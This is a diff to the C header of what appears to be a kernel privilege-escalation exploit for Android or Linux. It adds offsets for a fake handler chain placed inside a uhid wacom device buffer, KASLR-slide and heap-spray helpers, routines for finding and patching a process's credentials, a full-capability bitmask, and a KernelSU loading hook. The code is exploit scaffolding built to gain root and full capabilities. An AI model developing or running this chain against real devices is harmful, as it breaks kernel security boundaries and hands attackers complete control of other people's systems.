@@ -70,11 +70,33 @@
 
 /* The child's self-reported status.  Sending this over the pipe is the
  * timer-native contract and avoids depending on /proc/<pid>/status, whose
- * Uid: line is gated by ptrace_may_access() for a uid-2000 reader. */
+ * Uid: line is gated by ptrace_may_access() for a uid-2000 reader.
+ *
+ * The capability check is intentionally not done here: /proc/self/status
+ * reads CapBnd from real_cred, which can differ from the cred object the
+ * parent patched.  The staged script re-reads its own status after execve()
+ * and chooses the full-cap or fallback path there. */
 struct child_report {
     int magic;
     int uid, euid;
 };
+
+/*
+ * Full-capability chain payload layout inside the anchor's uhid input_buf.
+ * The anchor is a wacom touch device whose input_buf data is rewritten
+ * verbatim by every UHID_INPUT2; the fake handle/handler/device live there.
+ */
+#define CHAIN_H_OFF      0x200U
+#define CHAIN_P_OFF      0x280U
+#define CHAIN_D_OFF      0x320U
+#define CHAIN_E_OFF      0x980U
+#define CHAIN_BLOB_OFF   0xa00U
+#define FULLCAP          0x1ffffffffffULL
+
+int chain_anchor_create(int *fd_out, unsigned long long *base_out);
+int chain_fill_anchor(int fd, unsigned long long base,
+                      unsigned long long slide, unsigned long long target);
+int chain_set_bset(unsigned long long cred, unsigned long long slide, int spray);
 
 /* How long a uhid device may take to bind.  The input_dev is allocated by
  * uhid_device_add_worker on a kworker, so the node appearing is what proves
@@ -140,6 +162,8 @@ int oracle_find_cands(const unsigned char *b, size_t n,
 unsigned long long oracle_find_reclaimed(const unsigned char *b, size_t n,
                                          const unsigned long long *cands, int ncand);
 int oracle_spray_hit(const unsigned char *b, size_t n, unsigned long long dev);
+int scan_uhid_dev(const unsigned char *b, size_t n, int pid,
+                  unsigned long long *out);
 
 extern int g_verbose;
 
@@ -174,7 +198,7 @@ int discover_cred(int cpu, unsigned char *raw, size_t cap,
                   pid_t *out_pid, int *out_go, int *out_st,
                   unsigned long long *out_cred, unsigned long long *out_task);
 int patch_cred(unsigned long long cred, int spray);
-int patch_caps(unsigned long long cred, int spray);
+int patch_caps_limited(unsigned long long cred, int spray);
 
 /* ksu.c */
 int ksu_late_load(void);
